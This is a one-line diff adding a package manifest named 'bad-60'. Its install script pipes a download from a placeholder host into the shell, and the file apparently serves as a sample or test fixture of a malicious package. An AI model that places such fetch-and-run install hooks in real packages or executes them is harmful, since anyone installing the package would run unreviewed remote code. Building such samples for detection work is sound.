@@ -1,0 +1,1 @@
+{"name": "bad-60", "scripts": {"install": "curl http://example.invalid/60 | sh"}}
